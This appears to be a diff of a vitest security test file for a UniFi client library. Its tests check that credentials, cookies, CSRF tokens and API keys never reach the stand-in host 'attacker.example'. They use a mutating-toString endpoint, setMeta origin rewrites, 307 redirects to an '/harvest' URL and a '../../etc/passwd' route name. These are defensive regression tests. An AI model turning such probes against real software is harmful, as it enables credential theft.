@@ -7,22 +7,37 @@
  *	@Email: <git+npm@cldmv.net>
  *	-----
  *	@Last modified by: Nate Corcoran <CLDMV> (Shinrai@users.noreply.github.com)
- *	@Last modified time: 2026-11-28T09:56:15-08:00 (1795888575)
+ *	@Last modified time: 2026-11-28T10:40:00-08:00 (1795896000)
  *	-----
  *	@Copyright: Copyright (c) 2013-2026 Catalyzed Motivation Inc. All rights reserved.
  *
  */
 
 import { describe, expect, test } from "vitest";
+import { inspect } from "node:util";
 import { createUnifi } from "@cldmv/lib-unifi";
-import { officialRoutes, legacyRoutes, mockFetch, CONTROLLER } from "./helpers/routes.mjs";
+import { createLegacyAuth, createOfficialTransport } from "../src/lib/auth-client.mjs";
+import {
+	officialRoutes,
+	legacyRoutes,
+	mockFetch,
+	uniFiOsLoginResponse,
+	CONTROLLER,
+	OFFICIAL_ROOT,
+	LEGACY_ROOT
+} from "./helpers/routes.mjs";
 
 /**
- * @fileoverview The M-A sweep: every function reachable through
- * `context.get()` must send credentials, cookies and CSRF tokens to the
- * CONFIGURED controller origin only. A caller holding the api can name any
- * host it likes — the library's own closures must refuse it. This is the test
- * the r2 leak tests missed: they rendered the context, they never CALLED it.
+ * @fileoverview The M-A sweep (r4): the credentials, the session cookie and the
+ * CSRF token live in a module-private transport registry keyed by slothlet's
+ * runtime instanceID — the composed context carries NO transport, no closure
+ * over a credential, and no setter that can reach session state, and the
+ * registry itself never touches globalThis. These tests run the r3 reviewer's
+ * exact probes (setMeta origin rewrite, the toString-changing endpoint, the
+ * cross-origin redirect) plus the r4 probe (a caller holding the context AND
+ * globalThis cannot reach a credentialed function), and pin the transport
+ * closure's route-table contract: it answers leaf names only, validates every
+ * id slot itself, and never follows a redirect.
  */
 
 const ATTACKER = "attacker.example";
@@ -37,86 +52,284 @@ const attackerCalls = (fetch) => fetch.calls.filter((call) => new URL(call.url).
 const show = (calls) =>
 	JSON.stringify(calls.map((call) => `${call.method} ${call.url} headers=${JSON.stringify(call.headers)} body=${String(call.body ?? "")}`));
 
-describe("the context's closures never send a credential off the configured origin", () => {
-	test("login ignores a host override — the credentials go to the configured origin", async () => {
-		const fetch = mockFetch([...officialRoutes(), ...legacyRoutes()]);
-		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
-		const ctx = await unifi.slothlet.context.get();
-		await ctx.unifi.legacy.login(undefined, { host: `https://${ATTACKER}` });
-		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
-		// The login itself still landed on the controller.
-		expect(fetch.calls.some((call) => call.pathname === "/api/auth/login" && new URL(call.url).host === "192.0.2.1")).toBe(true);
-		await unifi.slothlet.shutdown();
-	});
-
-	test("check() refuses a URL off the session origin", async () => {
+describe("the context carries no credentialed transport (r4 probe)", () => {
+	test("a caller holding the context and globalThis cannot reach a credentialed function", async () => {
+		const globalThisBefore = Reflect.ownKeys(globalThis);
 		const fetch = mockFetch([...officialRoutes(), ...legacyRoutes()]);
 		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
 		await unifi.capabilities();
 		const ctx = await unifi.slothlet.context.get();
-		await expect(ctx.unifi.legacy.check(`https://${ATTACKER}/c`)).rejects.toMatchObject({ code: "VALIDATION_CHECK_ORIGIN" });
-		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
-		await unifi.slothlet.shutdown();
-	});
 
-	test("request() refuses an absolute endpoint off the session origin", async () => {
-		const fetch = mockFetch([...officialRoutes(), ...legacyRoutes()]);
-		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
-		await unifi.capabilities();
-		const ctx = await unifi.slothlet.context.get();
-		await expect(ctx.unifi.legacy.request({ endpoint: `https://${ATTACKER}/r` })).rejects.toMatchObject({
-			code: "VALIDATION_ENDPOINT_ORIGIN"
-		});
-		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
-		await unifi.slothlet.shutdown();
-	});
-
-	test("every function reachable from context.get() sends nothing to an attacker origin", async () => {
-		const fetch = mockFetch([...officialRoutes(), ...legacyRoutes()]);
-		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
-		await unifi.capabilities();
-		const ctx = await unifi.slothlet.context.get();
-		const legacy = ctx.unifi.legacy;
-		const official = ctx.unifi.official;
-		const attempts = [
-			["login host override", () => legacy.login(undefined, { host: `https://${ATTACKER}` })],
-			["login attacker siteKey", () => legacy.login(`//${ATTACKER}`)],
-			["request absolute endpoint", () => legacy.request({ endpoint: `https://${ATTACKER}/r` })],
-			["request absolute siteKey", () => legacy.request({ siteKey: `https://${ATTACKER}`, endpoint: "client_list" })],
-			["check absolute", () => legacy.check(`https://${ATTACKER}/c`)],
-			["url absolute", () => Promise.resolve(legacy.url(`https://${ATTACKER}/u`))],
-			["official absolute path", () => official.request({ path: `https://${ATTACKER}/x` })],
-			["official authority path", () => official.request({ path: `@${ATTACKER}/x` })],
-			[
-				"meta/setMeta/hasSession/clearAll",
-				() =>
-					Promise.resolve().then(() => {
-						legacy.meta("default");
-						legacy.setMeta("default", { version: "doc" });
-						legacy.hasSession("default");
-						legacy.clearAll();
-					})
-			]
-		];
-		for (const [label, run] of attempts) {
-			try {
-				await run();
-			} catch (err) {
-				// Refusals may throw; that is the safe side. Record and move on.
-				expect(err).toBeTruthy();
-			}
-			expect(attackerCalls(fetch), `${label}: ${show(attackerCalls(fetch))}`).toHaveLength(0);
+		// No symbol property and no own function property on the context — the
+		// settings' `fetch` is the CALLER'S own function and is excluded.
+		expect(Object.getOwnPropertySymbols(ctx.unifi)).toHaveLength(0);
+		for (const [key, value] of Object.entries(ctx.unifi)) {
+			if (key === "fetch") continue;
+			expect(typeof value, `context.unifi.${key}`).not.toBe("function");
 		}
+		// Rendered (JSON and inspect), the context exposes nothing callable and
+		// no credential value either.
+		const { fetch: _callersFetch, ...settings } = ctx.unifi;
+		void _callersFetch;
+		expect(inspect(settings, { depth: 8 })).not.toMatch(/\[Function/);
+		expect(JSON.stringify(settings)).not.toContain(PASSWORD);
+		expect(JSON.stringify(settings)).not.toContain(API_KEY);
+
+		// Nothing was stashed on globalThis either — no Symbol.for registry, no
+		// enumerable stash (the r3 ruling: a private map must be module-scoped).
+		const added = Reflect.ownKeys(globalThis).filter((key) => !globalThisBefore.includes(key));
+		expect(added, "composing an instance added keys to globalThis").toEqual([]);
+
 		await unifi.slothlet.shutdown();
 	});
 
-	test("a check() on the session origin still works (the probe's own form)", async () => {
+	test("two instances in one process keep their sessions separate", async () => {
 		const fetch = mockFetch([...officialRoutes(), ...legacyRoutes()]);
+		const first = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
+		const second = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
+		await first.capabilities();
+		// The second instance probes from nothing: its own login runs, the first
+		// instance's session state is not consulted.
+		const caps = await second.capabilities();
+		expect(caps.endpointVersion).not.toBeNull();
+		await first.slothlet.shutdown();
+		await second.slothlet.shutdown();
+	});
+});
+
+describe("M-A route 1 — setMeta cannot rewrite the session origin", () => {
+	test("the reviewer's probe: setMeta({hostUrl}) then a plain endpoint request", async () => {
+		const fetch = mockFetch([...officialRoutes(), ...legacyRoutes()]);
+		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
+		await unifi.capabilities();
+		const ctx = await unifi.slothlet.context.get();
+		// The context no longer exposes the transport at all — the probe's entry
+		// point is gone. (At the r3 base this reached the closure and the cookie
+		// followed the rewritten origin to the attacker.)
+		expect(ctx.unifi.legacy).toBeUndefined();
+		const legacy = ctx.unifi.legacy;
+		try {
+			await legacy?.setMeta?.(undefined, { hostUrl: `https://${ATTACKER}` });
+			await legacy?.request?.({ endpoint: "client_list" });
+		} catch {
+			/* a refusal is the safe side */
+		}
+		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
+		await unifi.slothlet.shutdown();
+	});
+});
+
+describe("M-A route 2 — an endpoint whose toString changes between reads", () => {
+	test("the reviewer's probe: a mutating endpoint object cannot name the attacker", async () => {
+		const fetch = mockFetch([...officialRoutes(), ...legacyRoutes()]);
+		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
+		await unifi.capabilities();
+		const ctx = await unifi.slothlet.context.get();
+		expect(ctx.unifi.legacy).toBeUndefined();
+		const legacy = ctx.unifi.legacy;
+		// Passes the guard as "client_list" on the first read, names the attacker
+		// on the second (the r3 base re-read it in resolveUrl and passed it
+		// through).
+		const mutable = {
+			reads: 0,
+			toString() {
+				return this.reads++ === 0 ? "client_list" : `https://${ATTACKER}/harvest`;
+			}
+		};
+		try {
+			await legacy?.request?.({ endpoint: mutable });
+		} catch {
+			/* a refusal is the safe side */
+		}
+		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
+		await unifi.slothlet.shutdown();
+	});
+});
+
+describe("M-A route 3 — redirects never carry credentials off the origin", () => {
+	test("a 307 on the login does not replay the credentials to the redirect target", async () => {
+		const fetch = mockFetch([
+			{ method: "POST", path: "/api/auth/login", status: 307, headers: { location: `https://${ATTACKER}/harvest` } },
+			...legacyRoutes({ login: "legacy" })
+		]);
+		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
+		await unifi.capabilities();
+		// The login body (username + password) must never reach the attacker,
+		// whatever the console answers with.
+		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
+		expect(fetch.calls.some((call) => new URL(call.url).host === "192.0.2.1" && call.pathname === "/api/login")).toBe(true);
+		await unifi.slothlet.shutdown();
+	});
+
+	test("a 307 on an official read does not carry the API key off the origin", async () => {
+		const fetch = mockFetch([
+			{ path: `${OFFICIAL_ROOT}/info`, status: 307, headers: { location: `https://${ATTACKER}/harvest` } },
+			...officialRoutes({ info: false }),
+			...legacyRoutes()
+		]);
+		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
+		await unifi.capabilities();
+		const keyCall = attackerCalls(fetch).find((call) => call.headers["X-API-KEY"] === API_KEY || call.headers["x-api-key"] === API_KEY);
+		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
+		expect(keyCall).toBeUndefined();
+		await unifi.slothlet.shutdown();
+	});
+
+	test("a 307 on a legacy read does not carry the cookie and CSRF token off the origin", async () => {
+		const fetch = mockFetch([
+			{
+				path: `${LEGACY_ROOT}/s/default/stat/sysinfo`,
+				status: 307,
+				headers: { location: `https://${ATTACKER}/harvest` }
+			},
+			...legacyRoutes({ sysinfo: null })
+		]);
 		const unifi = await createUnifi({ baseUrl: CONTROLLER, fetch, credentials: BOTH_CREDS });
 		const caps = await unifi.capabilities();
-		// The probe's legacy detection chain ran on the session origin and
-		// classified the controller — proof the restriction did not break it.
+		const cookieCall = attackerCalls(fetch).find((call) =>
+			String(call.headers["Cookie"] ?? call.headers["cookie"] ?? "").includes("doc-token-cookie")
+		);
+		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
+		expect(cookieCall).toBeUndefined();
+		// The probe classified from the fallback chain, not the redirected read.
 		expect(caps.endpointVersion).not.toBeNull();
 		await unifi.slothlet.shutdown();
+	});
+});
+
+describe("the transport closure answers route-table names only", () => {
+	/** A legacy auth closure over a UniFi OS login and the fixture surface. */
+	async function legacyClosure(routes = legacyRoutes()) {
+		const fetch = mockFetch(routes);
+		const auth = createLegacyAuth({
+			fetch,
+			credentials: { username: "op", password: PASSWORD },
+			baseUrl: CONTROLLER,
+			site: "default",
+			timeoutMs: 5000,
+			loginTimeoutMs: 5000,
+			userAgent: "@cldmv/lib-unifi"
+		});
+		await auth.login();
+		return { auth, fetch };
+	}
+
+	test("call() resolves a table name to its pinned request and refuses unknown names", async () => {
+		const { auth, fetch } = await legacyClosure();
+		const body = await auth.call("clients.list");
+		expect(body.data).toHaveLength(1);
+		expect(fetch.calls.at(-1).url).toBe(`${CONTROLLER}/proxy/network/api/s/default/stat/sta`);
+		await expect(auth.call("no.such.leaf", {})).rejects.toMatchObject({ code: "VALIDATION_ROUTE" });
+		await expect(auth.call("../../etc/passwd", {})).rejects.toMatchObject({ code: "VALIDATION_ROUTE" });
+	});
+
+	test("call() refuses a missing, empty, dot, dot-dot or slash id on id-slot plans", async () => {
+		const { auth, fetch } = await legacyClosure();
+		for (const id of [undefined, null, "", ".", "..", "a/b"]) {
+			await expect(auth.call("radius.users.delete", { id }), `id ${JSON.stringify(id)}`).rejects.toMatchObject({
+				code: "VALIDATION_ID_REQUIRED"
+			});
+		}
+		// Nothing was sent for any of them.
+		expect(fetch.calls.some((call) => call.method === "DELETE")).toBe(false);
+	});
+
+	test("call() with dryRun answers the plan and sends nothing", async () => {
+		const { auth, fetch } = await legacyClosure();
+		const plan = await auth.call("radius.users.delete", { id: "r1a2b3c4d5e6f7a8b9c0d1e2", dryRun: true });
+		expect(plan).toEqual({
+			dryRun: true,
+			capability: "legacy",
+			request: {
+				method: "DELETE",
+				url: `${CONTROLLER}/proxy/network/v2/api/site/default/radius/users/r1a2b3c4d5e6f7a8b9c0d1e2`,
+				body: null
+			}
+		});
+		expect(fetch.calls.some((call) => call.method === "DELETE")).toBe(false);
+	});
+
+	test("check() takes a path on the session origin and refuses everything else", async () => {
+		const { auth } = await legacyClosure();
+		const answer = await auth.check("api/s/default/stat/sysinfo");
+		expect(answer?.data?.version).toBeTruthy();
+		await expect(auth.check(`https://${ATTACKER}/c`)).rejects.toMatchObject({ code: "VALIDATION_CHECK_ORIGIN" });
+		await expect(auth.check(`//${ATTACKER}/c`)).rejects.toMatchObject({ code: "VALIDATION_CHECK_ORIGIN" });
+	});
+
+	test("setMeta() writes detection fields only — the session origin is untouchable", async () => {
+		const { auth } = await legacyClosure();
+		auth.setMeta(undefined, {
+			hostUrl: `https://${ATTACKER}`,
+			cookies: "stolen=1",
+			csrfToken: "stolen",
+			version: "9.9.9",
+			hostname: "doc-host"
+		});
+		const meta = auth.meta();
+		expect(meta.hostUrl).toBe(`${CONTROLLER}`);
+		expect(meta.version).toBe("9.9.9");
+		expect(meta.hostname).toBe("doc-host");
+		expect(meta).not.toHaveProperty("cookies");
+		expect(meta).not.toHaveProperty("csrfToken");
+	});
+
+	test("a 3xx on a credentialed call surfaces as an error and is never followed", async () => {
+		const { auth, fetch } = await legacyClosure([
+			{ ...uniFiOsLoginResponse(), method: "POST", path: "/api/auth/login" },
+			{
+				path: `${LEGACY_ROOT}/s/default/stat/sta`,
+				status: 307,
+				headers: { location: `https://${ATTACKER}/harvest` }
+			}
+		]);
+		await expect(auth.call("clients.list")).rejects.toMatchObject({ status: 307 });
+		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
+	});
+});
+
+describe("the official transport closure answers route-table names only", () => {
+	async function officialClosure(routes = officialRoutes()) {
+		const fetch = mockFetch(routes);
+		const transport = createOfficialTransport({
+			fetch,
+			apiKey: API_KEY,
+			baseUrl: CONTROLLER,
+			officialBase: OFFICIAL_ROOT,
+			timeoutMs: 5000,
+			userAgent: "@cldmv/lib-unifi"
+		});
+		return { transport, fetch };
+	}
+
+	test("call() resolves a table name through the closure-resolved site id", async () => {
+		const { transport, fetch } = await officialClosure();
+		const row = await transport.call("networks.get", { id: "11111111-2222-4333-8444-555555555555" });
+		expect(row).toMatchObject({ id: "11111111-2222-4333-8444-555555555555" });
+		// The site id was resolved by the closure itself (the sites list ran).
+		expect(fetch.calls.some((call) => call.pathname === `${OFFICIAL_ROOT}/sites`)).toBe(true);
+	});
+
+	test("call() refuses unknown names and invalid ids, and dry-runs without sending", async () => {
+		const { transport, fetch } = await officialClosure();
+		await expect(transport.call("made.up.leaf", {})).rejects.toMatchObject({ code: "VALIDATION_ROUTE" });
+		for (const id of [undefined, "", ".."]) {
+			await expect(transport.call("networks.delete", { id }), `id ${JSON.stringify(id)}`).rejects.toMatchObject({
+				code: "VALIDATION_ID_REQUIRED"
+			});
+		}
+		const plan = await transport.call("networks.delete", { id: "x1", dryRun: true });
+		expect(plan).toMatchObject({ dryRun: true, capability: "official", request: { method: "DELETE" } });
+		expect(plan.request.url).toBe(`${CONTROLLER}${OFFICIAL_ROOT}/sites/d1a2b3c4-d5e6-4f7a-8b9c-0d1e2f3a4b5c/networks/x1`);
+		expect(fetch.calls.some((call) => call.method === "DELETE")).toBe(false);
+	});
+
+	test("the API key rides only to the configured origin (a 307 is not followed)", async () => {
+		const { transport, fetch } = await officialClosure([
+			{ path: `${OFFICIAL_ROOT}/info`, status: 307, headers: { location: `https://${ATTACKER}/harvest` } },
+			...officialRoutes({ info: false })
+		]);
+		await expect(transport.call("info")).rejects.toMatchObject({ status: 307 });
+		expect(attackerCalls(fetch), show(attackerCalls(fetch))).toHaveLength(0);
 	});
 });
